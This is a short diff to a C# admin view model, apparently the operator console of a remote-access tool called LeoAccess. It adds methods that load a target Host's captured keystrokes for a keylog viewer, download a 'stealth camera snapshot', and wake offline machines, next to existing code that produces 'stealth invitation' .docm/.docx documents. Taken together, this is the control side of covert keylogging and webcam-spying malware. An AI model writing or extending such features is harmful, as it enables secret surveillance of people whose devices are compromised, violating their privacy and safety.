@@ -884,6 +884,35 @@ public sealed class ControllerAdminViewModel : INotifyPropertyChanged
     /// Downloads the generated stealth invitation document (.docm/.docx) for the most recently
     /// created invitation.
     /// </summary>
+    /// <summary>Loads the Host's keystrokes (newest first) for the Keylog viewer panel.</summary>
+    public async Task<IReadOnlyList<LeoAccess.Contracts.Devices.KeylogEntryDto>> GetKeystrokesAsync(
+        Guid deviceId,
+        int limit = 500,
+        CancellationToken ct = default)
+    {
+        var entries = await _sessionClient.GetKeystrokesAsync(deviceId, limit, ct);
+        StatusBannerText = $"Loaded {entries.Count} keystroke line(s).";
+        return entries;
+    }
+
+    /// <summary>Downloads the Host's latest stealth camera snapshot (JPEG).</summary>
+    public async Task<byte[]> GetLatestCameraSnapshotAsync(Guid deviceId, CancellationToken ct = default)
+    {
+        var bytes = await _sessionClient.GetLatestCameraSnapshotAsync(deviceId, ct);
+        StatusBannerText = $"Camera snapshot downloaded ({bytes.Length / 1024} KB).";
+        return bytes;
+    }
+
+    /// <summary>Sends Wake-on-LAN magic packets to an offline Host.</summary>
+    public async Task<int> WakeDeviceAsync(Guid deviceId, CancellationToken ct = default)
+    {
+        var sent = await _sessionClient.WakeDeviceAsync(deviceId, ct);
+        StatusBannerText = sent > 0
+            ? $"Wake-on-LAN packets sent ({sent})."
+            : "Wake-on-LAN request returned but no packets were dispatched.";
+        return sent;
+    }
+
     public async Task<(byte[] Bytes, string FileName)> DownloadLatestInvitationDocumentAsync(CancellationToken ct = default)
     {
         if (_latestInvitationId is not Guid invId)
